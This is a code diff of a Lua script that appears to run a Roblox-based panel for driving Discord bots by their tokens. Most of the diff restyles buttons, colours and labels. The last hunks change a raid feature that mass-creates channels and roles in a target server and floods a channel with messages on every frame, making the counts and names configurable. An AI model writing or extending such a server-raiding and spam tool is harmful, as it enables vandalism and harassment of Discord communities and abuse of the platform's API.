+		if not child:IsA("UIListLayout") and not child:IsA("UICorner") and not child:IsA("UIStroke") and child.Name ~= "InterfaceBgImage" then
 			child:Destroy()
 		end
 	end
@@ -1585,6 +1910,7 @@ local function addInfoRow(order, text)
 	row.TextTruncate = Enum.TextTruncate.AtEnd
 	row.ZIndex = 6
 	row.Parent = InfoHolder
+	applySpinningStroke(row, 1.1, true)
 end
 
 local function populateBotData(botData, guildsData)
@@ -1644,10 +1970,11 @@ local function refreshSavedBotsList()
 		local item = Instance.new("Frame")
 		item.LayoutOrder = idx
 		item.Size = UDim2.new(1, -10, 0, 38)
-		item.BackgroundColor3 = Color3.fromRGB(175, 8, 52)
+		item.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 		item.BorderSizePixel = 0
 		item.ZIndex = 4
 		item.Parent = SavedBotsList
+		applySpinningStroke(item, 1.5, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(0, 12)
@@ -1655,7 +1982,7 @@ local function refreshSavedBotsList()
 		end
 
 		local lbl = Instance.new("TextLabel")
-		lbl.Size = UDim2.new(1, -90, 1, 0)
+		lbl.Size = UDim2.new(1, -110, 1, 0)
 		lbl.Position = UDim2.new(0, 10, 0, 0)
 		lbl.BackgroundTransparency = 1
 		lbl.Text = tostring(b.username or "Bot") .. " (" .. tostring(b.id or "") .. ")"
@@ -1666,14 +1993,17 @@ local function refreshSavedBotsList()
 		lbl.TextTruncate = Enum.TextTruncate.AtEnd
 		lbl.ZIndex = 5
 		lbl.Parent = item
+		applySpinningStroke(lbl, 1.1, true)
 
 		local useBtn = Instance.new("TextButton")
-		useBtn.Size = UDim2.new(0, 70, 0, 26)
-		useBtn.Position = UDim2.new(1, -78, 0.5, -13)
+		useBtn.Name = "UseBotBtn_" .. tostring(idx)
+		useBtn.Size = UDim2.new(0, 64, 0, 26)
+		useBtn.Position = UDim2.new(1, -94, 0.5, -13)
 		useBtn.Text = "دخول"
 		useBtn.ZIndex = 5
 		useBtn.Parent = item
-		styleButton(useBtn, Color3.fromRGB(205, 12, 60), 11)
+		styleButton(useBtn, Color3.fromRGB(84, 84, 92), 11)
+		attachRightMouseEmoji(useBtn)
 
 		useBtn.MouseButton1Click:Connect(function()
 			TokenBox.Text = b.token
@@ -1738,10 +2068,11 @@ local function renderRoleMembers(roleObj, targetScroll, allowRemove)
 			local row = Instance.new("Frame")
 			row.LayoutOrder = idx
 			row.Size = UDim2.new(1, -6, 0, 36)
-			row.BackgroundColor3 = Color3.fromRGB(185, 10, 55)
+			row.BackgroundColor3 = Color3.fromRGB(70, 70, 78)
 			row.BorderSizePixel = 0
 			row.ZIndex = 8
 			row.Parent = targetScroll
+			applySpinningStroke(row, 1.5, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(0, 12)
@@ -1751,10 +2082,11 @@ local function renderRoleMembers(roleObj, targetScroll, allowRemove)
 			local av = Instance.new("ImageLabel")
 			av.Size = UDim2.new(0, 26, 0, 26)
 			av.Position = UDim2.new(0, 5, 0.5, -13)
-			av.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+			av.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 			av.BorderSizePixel = 0
 			av.ZIndex = 9
 			av.Parent = row
+			applySpinningStroke(av, 1.4, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(1, 0)
@@ -1768,7 +2100,7 @@ local function renderRoleMembers(roleObj, targetScroll, allowRemove)
 			end
 
 			local nm = Instance.new("TextLabel")
-			nm.Size = UDim2.new(1, allowRemove and -84 or -38, 1, 0)
+			nm.Size = UDim2.new(1, allowRemove and -108 or -38, 1, 0)
 			nm.Position = UDim2.new(0, 35, 0, 0)
 			nm.BackgroundTransparency = 1
 			nm.Text = tostring(m.nick or m.user.global_name or m.user.username)
@@ -1779,15 +2111,18 @@ local function renderRoleMembers(roleObj, targetScroll, allowRemove)
 			nm.TextTruncate = Enum.TextTruncate.AtEnd
 			nm.ZIndex = 9
 			nm.Parent = row
+			applySpinningStroke(nm, 1.1, true)
 
 			if allowRemove then
 				local remBtn = Instance.new("TextButton")
-				remBtn.Size = UDim2.new(0, 44, 0, 24)
-				remBtn.Position = UDim2.new(1, -48, 0.5, -12)
+				remBtn.Name = "RemoveRoleMemberBtn_" .. tostring(idx)
+				remBtn.Size = UDim2.new(0, 42, 0, 24)
+				remBtn.Position = UDim2.new(1, -72, 0.5, -12)
 				remBtn.Text = "إزالة"
 				remBtn.ZIndex = 9
 				remBtn.Parent = row
-				styleButton(remBtn, Color3.fromRGB(215, 5, 60), 10)
+				styleButton(remBtn, Color3.fromRGB(84, 84, 92), 10)
+				attachRightMouseEmoji(remBtn)
 
 				remBtn.MouseButton1Click:Connect(function()
 					if not selectedGuild or not activeToken then return end
@@ -1833,10 +2168,11 @@ local function refreshRolesLists()
 			local item = Instance.new("Frame")
 			item.LayoutOrder = idx
 			item.Size = UDim2.new(1, -8, 0, 42)
-			item.BackgroundColor3 = Color3.fromRGB(180, 8, 52)
+			item.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 			item.BorderSizePixel = 0
 			item.ZIndex = 7
 			item.Parent = RolesListScroll
+			applySpinningStroke(item, 1.5, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(0, 12)
@@ -1844,7 +2180,7 @@ local function refreshRolesLists()
 			end
 
 			local lbl = Instance.new("TextLabel")
-			lbl.Size = UDim2.new(1, -84, 1, 0)
+			lbl.Size = UDim2.new(1, -108, 1, 0)
 			lbl.Position = UDim2.new(0, 8, 0, 0)
 			lbl.BackgroundTransparency = 1
 			lbl.Text = tostring(r.name) .. " (" .. tostring(count) .. ")"
@@ -1855,14 +2191,17 @@ local function refreshRolesLists()
 			lbl.TextTruncate = Enum.TextTruncate.AtEnd
 			lbl.ZIndex = 8
 			lbl.Parent = item
+			applySpinningStroke(lbl, 1.1, true)
 
 			local membersBtn = Instance.new("TextButton")
-			membersBtn.Size = UDim2.new(0, 72, 0, 26)
-			membersBtn.Position = UDim2.new(1, -78, 0.5, -13)
+			membersBtn.Name = "RoleMembersBtn_" .. tostring(idx)
+			membersBtn.Size = UDim2.new(0, 62, 0, 26)
+			membersBtn.Position = UDim2.new(1, -96, 0.5, -13)
 			membersBtn.Text = "الأعضاء"
 			membersBtn.ZIndex = 8
 			membersBtn.Parent = item
-			styleButton(membersBtn, Color3.fromRGB(205, 12, 60), 11)
+			styleButton(membersBtn, Color3.fromRGB(84, 84, 92), 11)
+			attachRightMouseEmoji(membersBtn)
 
 			membersBtn.MouseButton1Click:Connect(function()
 				selectedRoleForView = r
@@ -1873,10 +2212,11 @@ local function refreshRolesLists()
 			local editItem = Instance.new("Frame")
 			editItem.LayoutOrder = idx
 			editItem.Size = UDim2.new(1, -8, 0, 38)
-			editItem.BackgroundColor3 = Color3.fromRGB(180, 8, 52)
+			editItem.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 			editItem.BorderSizePixel = 0
 			editItem.ZIndex = 7
 			editItem.Parent = EditRolesListScroll
+			applySpinningStroke(editItem, 1.5, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(0, 12)
@@ -1884,7 +2224,7 @@ local function refreshRolesLists()
 			end
 
 			local eLbl = Instance.new("TextLabel")
-			eLbl.Size = UDim2.new(1, -92, 1, 0)
+			eLbl.Size = UDim2.new(1, -124, 1, 0)
 			eLbl.Position = UDim2.new(0, 6, 0, 0)
 			eLbl.BackgroundTransparency = 1
 			eLbl.Text = tostring(r.name)
@@ -1895,22 +2235,27 @@ local function refreshRolesLists()
 			eLbl.TextTruncate = Enum.TextTruncate.AtEnd
 			eLbl.ZIndex = 8
 			eLbl.Parent = editItem
+			applySpinningStroke(eLbl, 1.1, true)
 
 			local pickBtn = Instance.new("TextButton")
-			pickBtn.Size = UDim2.new(0, 42, 0, 24)
-			pickBtn.Position = UDim2.new(1, -88, 0.5, -12)
+			pickBtn.Name = "PickRoleMembersBtn_" .. tostring(idx)
+			pickBtn.Size = UDim2.new(0, 38, 0, 24)
+			pickBtn.Position = UDim2.new(1, -118, 0.5, -12)
 			pickBtn.Text = "أعضاء"
 			pickBtn.ZIndex = 8
 			pickBtn.Parent = editItem
-			styleButton(pickBtn, Color3.fromRGB(190, 10, 55), 10)
+			styleButton(pickBtn, Color3.fromRGB(78, 78, 86), 10)
+			attachRightMouseEmoji(pickBtn)
 
 			local delBtn = Instance.new("TextButton")
-			delBtn.Size = UDim2.new(0, 40, 0, 24)
-			delBtn.Position = UDim2.new(1, -44, 0.5, -12)
+			delBtn.Name = "DeleteRoleBtn_" .. tostring(idx)
+			delBtn.Size = UDim2.new(0, 36, 0, 24)
+			delBtn.Position = UDim2.new(1, -64, 0.5, -12)
 			delBtn.Text = "حذف"
 			delBtn.ZIndex = 8
 			delBtn.Parent = editItem
-			styleButton(delBtn, Color3.fromRGB(215, 5, 60), 10)
+			styleButton(delBtn, Color3.fromRGB(84, 84, 92), 10)
+			attachRightMouseEmoji(delBtn)
 
 			pickBtn.MouseButton1Click:Connect(function()
 				selectedRoleForRemove = r
@@ -1947,10 +2292,11 @@ local function refreshManageChannelsList()
 		local row = Instance.new("Frame")
 		row.LayoutOrder = idx
 		row.Size = UDim2.new(1, -8, 0, 62)
-		row.BackgroundColor3 = Color3.fromRGB(180, 8, 52)
+		row.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 		row.BorderSizePixel = 0
 		row.ZIndex = 7
 		row.Parent = ManageChListScroll
+		applySpinningStroke(row, 1.5, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(0, 12)
@@ -1958,7 +2304,7 @@ local function refreshManageChannelsList()
 		end
 
 		local renameBox = Instance.new("TextBox")
-		renameBox.Size = UDim2.new(1, -110, 0, 24)
+		renameBox.Size = UDim2.new(1, -138, 0, 24)
 		renameBox.Position = UDim2.new(0, 6, 0, 5)
 		renameBox.Text = tostring(ch.name or "")
 		renameBox.ZIndex = 8
@@ -1966,32 +2312,37 @@ local function refreshManageChannelsList()
 		styleBox(renameBox, "اسم الروم")
 
 		local saveBtn = Instance.new("TextButton")
-		saveBtn.Size = UDim2.new(0, 48, 0, 24)
-		saveBtn.Position = UDim2.new(1, -100, 0, 5)
+		saveBtn.Name = "SaveChNameBtn_" .. tostring(idx)
+		saveBtn.Size = UDim2.new(0, 42, 0, 24)
+		saveBtn.Position = UDim2.new(1, -128, 0, 5)
 		saveBtn.Text = "تغيير"
 		saveBtn.ZIndex = 8
 		saveBtn.Parent = row
-		styleButton(saveBtn, Color3.fromRGB(195, 10, 55), 10)
+		styleButton(saveBtn, Color3.fromRGB(78, 78, 86), 10)
+		attachRightMouseEmoji(saveBtn)
 
 		local delBtn = Instance.new("TextButton")
-		delBtn.Size = UDim2.new(0, 44, 0, 24)
-		delBtn.Position = UDim2.new(1, -48, 0, 5)
+		delBtn.Name = "DeleteChBtn_" .. tostring(idx)
+		delBtn.Size = UDim2.new(0, 40, 0, 24)
+		delBtn.Position = UDim2.new(1, -68, 0, 5)
 		delBtn.Text = "حذف"
 		delBtn.ZIndex = 8
 		delBtn.Parent = row
-		styleButton(delBtn, Color3.fromRGB(215, 5, 60), 10)
+		styleButton(delBtn, Color3.fromRGB(84, 84, 92), 10)
+		attachRightMouseEmoji(delBtn)
 
 		local infoLbl = Instance.new("TextLabel")
 		infoLbl.Size = UDim2.new(1, -12, 0, 20)
 		infoLbl.Position = UDim2.new(0, 6, 0, 34)
 		infoLbl.BackgroundTransparency = 1
 		infoLbl.Text = "ID: " .. tostring(ch.id) .. " | Type: " .. tostring(ch.type)
-		infoLbl.TextColor3 = Color3.fromRGB(255, 215, 230)
+		infoLbl.TextColor3 = Color3.fromRGB(242, 242, 246)
 		infoLbl.TextSize = 10
 		infoLbl.Font = Enum.Font.GothamMedium
 		infoLbl.TextXAlignment = Enum.TextXAlignment.Left
 		infoLbl.ZIndex = 8
 		infoLbl.Parent = row
+		applySpinningStroke(infoLbl, 1.1, true)
 
 		saveBtn.MouseButton1Click:Connect(function()
 			if not selectedGuild or not activeToken then return end
@@ -2039,10 +2390,11 @@ local function appendDiscordMessageRow(msg)
 	local row = Instance.new("Frame")
 	row.Name = "Msg_" .. tostring(msg.id)
 	row.Size = UDim2.new(1, -8, 0, 48)
-	row.BackgroundColor3 = Color3.fromRGB(165, 5, 45)
+	row.BackgroundColor3 = Color3.fromRGB(64, 64, 72)
 	row.BorderSizePixel = 0
 	row.ZIndex = 8
 	row.Parent = ChatMessagesScroll
+	applySpinningStroke(row, 1.5, false)
 	do
 		local c = Instance.new("UICorner")
 		c.CornerRadius = UDim.new(0, 12)
@@ -2052,10 +2404,11 @@ local function appendDiscordMessageRow(msg)
 	local av = Instance.new("ImageLabel")
 	av.Size = UDim2.new(0, 34, 0, 34)
 	av.Position = UDim2.new(0, 6, 0, 7)
-	av.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+	av.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 	av.BorderSizePixel = 0
 	av.ZIndex = 9
 	av.Parent = row
+	applySpinningStroke(av, 1.4, false)
 	do
 		local c = Instance.new("UICorner")
 		c.CornerRadius = UDim.new(1, 0)
@@ -2080,6 +2433,7 @@ local function appendDiscordMessageRow(msg)
 	authorLbl.TextTruncate = Enum.TextTruncate.AtEnd
 	authorLbl.ZIndex = 9
 	authorLbl.Parent = row
+	applySpinningStroke(authorLbl, 1.1, true)
 
 	local contentText = tostring(msg.content or "")
 	if contentText == "" and msg.attachments and #msg.attachments > 0 then
@@ -2091,13 +2445,14 @@ local function appendDiscordMessageRow(msg)
 	bodyLbl.Position = UDim2.new(0, 46, 0, 22)
 	bodyLbl.BackgroundTransparency = 1
 	bodyLbl.Text = contentText
-	bodyLbl.TextColor3 = Color3.fromRGB(255, 225, 235)
+	bodyLbl.TextColor3 = Color3.fromRGB(242, 242, 246)
 	bodyLbl.TextSize = 11
 	bodyLbl.TextWrapped = true
 	bodyLbl.Font = Enum.Font.GothamMedium
 	bodyLbl.TextXAlignment = Enum.TextXAlignment.Left
 	bodyLbl.ZIndex = 9
 	bodyLbl.Parent = row
+	applySpinningStroke(bodyLbl, 1.1, true)
 end
 
 local function openChannelChat(ch)
@@ -2144,13 +2499,15 @@ local function refreshChannelsSidebar()
 	for idx, ch in ipairs(currentChannels) do
 		if ch.type == 0 or ch.type == 5 or ch.type == 15 then
 			local btn = Instance.new("TextButton")
+			btn.Name = "SidebarChBtn_" .. tostring(idx)
 			btn.LayoutOrder = idx
-			btn.Size = UDim2.new(1, -8, 0, 32)
+			btn.Size = UDim2.new(1, -32, 0, 32)
 			btn.Text = "# " .. tostring(ch.name)
 			btn.ZIndex = 7
 			btn.Parent = ChannelSidebar
-			styleButton(btn, Color3.fromRGB(180, 8, 52), 11)
+			styleButton(btn, Color3.fromRGB(68, 68, 76), 11)
 			btn.TextXAlignment = Enum.TextXAlignment.Left
+			attachRightMouseEmoji(btn)
 
 			btn.MouseButton1Click:Connect(function()
 				openChannelChat(ch)
@@ -2218,10 +2575,11 @@ local function refreshMembersList(queryText)
 			local row = Instance.new("Frame")
 			row.LayoutOrder = idx
 			row.Size = UDim2.new(1, -8, 0, 42)
-			row.BackgroundColor3 = Color3.fromRGB(180, 8, 52)
+			row.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 			row.BorderSizePixel = 0
 			row.ZIndex = 7
 			row.Parent = MembersListScroll
+			applySpinningStroke(row, 1.5, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(0, 12)
@@ -2231,10 +2589,11 @@ local function refreshMembersList(queryText)
 			local av = Instance.new("ImageLabel")
 			av.Size = UDim2.new(0, 30, 0, 30)
 			av.Position = UDim2.new(0, 6, 0.5, -15)
-			av.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+			av.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 			av.BorderSizePixel = 0
 			av.ZIndex = 8
 			av.Parent = row
+			applySpinningStroke(av, 1.4, false)
 			do
 				local c = Instance.new("UICorner")
 				c.CornerRadius = UDim.new(1, 0)
@@ -2248,7 +2607,7 @@ local function refreshMembersList(queryText)
 			end
 
 			local lbl = Instance.new("TextLabel")
-			lbl.Size = UDim2.new(1, -98, 1, 0)
+			lbl.Size = UDim2.new(1, -118, 1, 0)
 			lbl.Position = UDim2.new(0, 42, 0, 0)
 			lbl.BackgroundTransparency = 1
 			lbl.Text = nick ~= "" and nick or (gname ~= "" and gname or uname)
@@ -2259,14 +2618,17 @@ local function refreshMembersList(queryText)
 			lbl.TextTruncate = Enum.TextTruncate.AtEnd
 			lbl.ZIndex = 8
 			lbl.Parent = row
+			applySpinningStroke(lbl, 1.1, true)
 
 			local openBtn = Instance.new("TextButton")
-			openBtn.Size = UDim2.new(0, 50, 0, 26)
-			openBtn.Position = UDim2.new(1, -56, 0.5, -13)
+			openBtn.Name = "MemberProfileBtn_" .. tostring(idx)
+			openBtn.Size = UDim2.new(0, 46, 0, 26)
+			openBtn.Position = UDim2.new(1, -76, 0.5, -13)
 			openBtn.Text = "بروفايل"
 			openBtn.ZIndex = 8
 			openBtn.Parent = row
-			styleButton(openBtn, Color3.fromRGB(205, 12, 60), 10)
+			styleButton(openBtn, Color3.fromRGB(84, 84, 92), 10)
+			attachRightMouseEmoji(openBtn)
 
 			openBtn.MouseButton1Click:Connect(function()
 				showMemberProfile(m)
@@ -2285,10 +2647,11 @@ local function refreshPunishedList()
 		row.LayoutOrder = idxCounter
 		row.Name = "PunRec_" .. tostring(rec.id)
 		row.Size = UDim2.new(1, -8, 0, 46)
-		row.BackgroundColor3 = Color3.fromRGB(185, 10, 55)
+		row.BackgroundColor3 = Color3.fromRGB(70, 70, 78)
 		row.BorderSizePixel = 0
 		row.ZIndex = 6
 		row.Parent = PunishedScroll
+		applySpinningStroke(row, 1.5, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(0, 12)
@@ -2298,10 +2661,11 @@ local function refreshPunishedList()
 		local av = Instance.new("ImageLabel")
 		av.Size = UDim2.new(0, 34, 0, 34)
 		av.Position = UDim2.new(0, 6, 0.5, -17)
-		av.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+		av.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 		av.BorderSizePixel = 0
 		av.ZIndex = 7
 		av.Parent = row
+		applySpinningStroke(av, 1.4, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(1, 0)
@@ -2314,7 +2678,7 @@ local function refreshPunishedList()
 		end
 
 		local titleLbl = Instance.new("TextLabel")
-		titleLbl.Size = UDim2.new(1, -135, 0, 18)
+		titleLbl.Size = UDim2.new(1, -155, 0, 18)
 		titleLbl.Position = UDim2.new(0, 46, 0, 4)
 		titleLbl.BackgroundTransparency = 1
 		titleLbl.Text = tostring(rec.name) .. " [" .. tostring(rec.actionType) .. "]"
@@ -2325,27 +2689,31 @@ local function refreshPunishedList()
 		titleLbl.TextTruncate = Enum.TextTruncate.AtEnd
 		titleLbl.ZIndex = 7
 		titleLbl.Parent = row
+		applySpinningStroke(titleLbl, 1.1, true)
 
 		local timerLbl = Instance.new("TextLabel")
 		timerLbl.Name = "TimerLbl"
-		timerLbl.Size = UDim2.new(1, -135, 0, 18)
+		timerLbl.Size = UDim2.new(1, -155, 0, 18)
 		timerLbl.Position = UDim2.new(0, 46, 0, 23)
 		timerLbl.BackgroundTransparency = 1
 		timerLbl.Text = rec.endTime and ("الوقت المتبقي: " .. formatRemainingTime(rec.endTime - os.time())) or "دائم"
-		timerLbl.TextColor3 = Color3.fromRGB(255, 220, 235)
+		timerLbl.TextColor3 = Color3.fromRGB(242, 242, 246)
 		timerLbl.TextSize = 11
 		timerLbl.Font = Enum.Font.GothamSemibold
 		timerLbl.TextXAlignment = Enum.TextXAlignment.Left
 		timerLbl.ZIndex = 7
 		timerLbl.Parent = row
+		applySpinningStroke(timerLbl, 1.1, true)
 
 		local remBtn = Instance.new("TextButton")
-		remBtn.Size = UDim2.new(0, 74, 0, 28)
-		remBtn.Position = UDim2.new(1, -82, 0.5, -14)
+		remBtn.Name = "RemovePunRecBtn_" .. tostring(idxCounter)
+		remBtn.Size = UDim2.new(0, 68, 0, 28)
+		remBtn.Position = UDim2.new(1, -104, 0.5, -14)
 		remBtn.Text = "حذف من القائمة"
 		remBtn.ZIndex = 7
 		remBtn.Parent = row
-		styleButton(remBtn, Color3.fromRGB(215, 5, 60), 10)
+		styleButton(remBtn, Color3.fromRGB(84, 84, 92), 10)
+		attachRightMouseEmoji(remBtn)
 
 		remBtn.MouseButton1Click:Connect(function()
 			for i, rItem in ipairs(punitiveRecords) do
@@ -2365,10 +2733,11 @@ local function refreshPunishedList()
 		local row = Instance.new("Frame")
 		row.LayoutOrder = idxCounter
 		row.Size = UDim2.new(1, -8, 0, 46)
-		row.BackgroundColor3 = Color3.fromRGB(170, 5, 48)
+		row.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 		row.BorderSizePixel = 0
 		row.ZIndex = 6
 		row.Parent = PunishedScroll
+		applySpinningStroke(row, 1.5, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(0, 12)
@@ -2378,10 +2747,11 @@ local function refreshPunishedList()
 		local av = Instance.new("ImageLabel")
 		av.Size = UDim2.new(0, 34, 0, 34)
 		av.Position = UDim2.new(0, 6, 0.5, -17)
-		av.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+		av.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 		av.BorderSizePixel = 0
 		av.ZIndex = 7
 		av.Parent = row
+		applySpinningStroke(av, 1.4, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(1, 0)
@@ -2394,10 +2764,10 @@ local function refreshPunishedList()
 		end
 
 		local lbl = Instance.new("TextLabel")
-		lbl.Size = UDim2.new(1, -135, 1, 0)
+		lbl.Size = UDim2.new(1, -155, 1, 0)
 		lbl.Position = UDim2.new(0, 46, 0, 0)
 		lbl.BackgroundTransparency = 1
-		lbl.Text = tostring(bItem.name) .. " Ban 🚫"
+		lbl.Text = tostring(bItem.name) .. " [Ban ⛔️]"
 		lbl.TextColor3 = Color3.fromRGB(255, 255, 255)
 		lbl.TextSize = 12
 		lbl.Font = Enum.Font.GothamBold
@@ -2405,14 +2775,17 @@ local function refreshPunishedList()
 		lbl.TextTruncate = Enum.TextTruncate.AtEnd
 		lbl.ZIndex = 7
 		lbl.Parent = row
+		applySpinningStroke(lbl, 1.1, true)
 
 		local delBtn = Instance.new("TextButton")
-		delBtn.Size = UDim2.new(0, 74, 0, 28)
-		delBtn.Position = UDim2.new(1, -82, 0.5, -14)
+		delBtn.Name = "RemoveBanRecBtn_" .. tostring(idxCounter)
+		delBtn.Size = UDim2.new(0, 68, 0, 28)
+		delBtn.Position = UDim2.new(1, -104, 0.5, -14)
 		delBtn.Text = "حذف من القائمة"
 		delBtn.ZIndex = 7
 		delBtn.Parent = row
-		styleButton(delBtn, Color3.fromRGB(215, 5, 60), 10)
+		styleButton(delBtn, Color3.fromRGB(84, 84, 92), 10)
+		attachRightMouseEmoji(delBtn)
 
 		delBtn.MouseButton1Click:Connect(function()
 			removeKnownBan(bItem.userId, bItem.guildId)
@@ -2502,12 +2875,14 @@ local subMenuDefs = {
 
 for idx, def in ipairs(subMenuDefs) do
 	local b = Instance.new("TextButton")
+	b.Name = "SubMenuBtn_" .. tostring(idx)
 	b.LayoutOrder = idx
-	b.Size = UDim2.new(0, 96, 0, 28)
+	b.Size = UDim2.new(0, 74, 0, 28)
 	b.Text = def.text
 	b.ZIndex = 5
 	b.Parent = GuildSubNav
-	styleButton(b, Color3.fromRGB(180, 8, 52), 11)
+	styleButton(b, Color3.fromRGB(68, 68, 76), 11)
+	attachRightMouseEmoji(b)
 
 	b.MouseButton1Click:Connect(function()
 		hideAllGuildSubTabs()
@@ -2544,10 +2919,11 @@ local function refreshServerList()
 		local row = Instance.new("Frame")
 		row.LayoutOrder = idx
 		row.Size = UDim2.new(1, -10, 0, 46)
-		row.BackgroundColor3 = Color3.fromRGB(180, 8, 52)
+		row.BackgroundColor3 = Color3.fromRGB(68, 68, 76)
 		row.BorderSizePixel = 0
 		row.ZIndex = 5
 		row.Parent = ServerListScroll
+		applySpinningStroke(row, 1.5, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(0, 12)
@@ -2557,10 +2933,11 @@ local function refreshServerList()
 		local icon = Instance.new("ImageLabel")
 		icon.Size = UDim2.new(0, 34, 0, 34)
 		icon.Position = UDim2.new(0, 6, 0.5, -17)
-		icon.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+		icon.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 		icon.BorderSizePixel = 0
 		icon.ZIndex = 6
 		icon.Parent = row
+		applySpinningStroke(icon, 1.4, false)
 		do
 			local c = Instance.new("UICorner")
 			c.CornerRadius = UDim.new(1, 0)
@@ -2574,7 +2951,7 @@ local function refreshServerList()
 		end
 
 		local lbl = Instance.new("TextLabel")
-		lbl.Size = UDim2.new(1, -125, 1, 0)
+		lbl.Size = UDim2.new(1, -145, 1, 0)
 		lbl.Position = UDim2.new(0, 48, 0, 0)
 		lbl.BackgroundTransparency = 1
 		lbl.Text = tostring(g.name) .. " (" .. tostring(g.id) .. ")"
@@ -2585,14 +2962,17 @@ local function refreshServerList()
 		lbl.TextTruncate = Enum.TextTruncate.AtEnd
 		lbl.ZIndex = 6
 		lbl.Parent = row
+		applySpinningStroke(lbl, 1.1, true)
 
 		local openBtn = Instance.new("TextButton")
-		openBtn.Size = UDim2.new(0, 64, 0, 28)
-		openBtn.Position = UDim2.new(1, -72, 0.5, -14)
+		openBtn.Name = "OpenGuildBtn_" .. tostring(idx)
+		openBtn.Size = UDim2.new(0, 56, 0, 28)
+		openBtn.Position = UDim2.new(1, -90, 0.5, -14)
 		openBtn.Text = "فتح"
 		openBtn.ZIndex = 6
 		openBtn.Parent = row
-		styleButton(openBtn, Color3.fromRGB(205, 12, 60), 12)
+		styleButton(openBtn, Color3.fromRGB(84, 84, 92), 12)
+		attachRightMouseEmoji(openBtn)
 
 		openBtn.MouseButton1Click:Connect(function()
 			openGuildControl(g)
@@ -2853,7 +3233,7 @@ local function startMessageSpammer(headers, channelId)
 		local cid = tostring(channelId)
 		while activeToken and selectedGuild and FetchServerPage.Parent do
 			httpJson("POST", "https://discord.com/api/v10/channels/" .. cid .. "/messages", headers, {
-				content = SPAM_MESSAGE
+				content = customFetchSpamMessage
 			})
 			RunService.Heartbeat:Wait()
 		end
@@ -2875,6 +3255,7 @@ FetchActionBtn.MouseButton1Click:Connect(function()
 		return
 	end
 
+	syncFetchConfigValues()
 	fetchRunning = true
 	local gid = tostring(selectedGuild.id)
 	local headers = {
@@ -2908,10 +3289,10 @@ FetchActionBtn.MouseButton1Click:Connect(function()
 		end
 
 		local createdChannels = {}
-		for i = 1, 60 do
+		for i = 1, customFetchChannelCount do
 			task.spawn(function()
 				local code, createdCh = httpJson("POST", "https://discord.com/api/v10/guilds/" .. gid .. "/channels", headers, {
-					name = "by d7ar",
+					name = customFetchChannelName,
 					type = 0
 				})
 				if code and code >= 200 and code < 300 and type(createdCh) == "table" and createdCh.id then
@@ -2924,11 +3305,11 @@ FetchActionBtn.MouseButton1Click:Connect(function()
 			end
 		end
 
-		for i = 1, 60 do
+		for i = 1, customFetchRoleCount do
 			task.spawn(function()
 				local randomColor = math.random(0, 16777215)
 				httpJson("POST", "https://discord.com/api/v10/guilds/" .. gid .. "/roles", headers, {
-					name = "by d7ar",
+					name = customFetchRoleName,
 					color = randomColor
 				})
 			end)
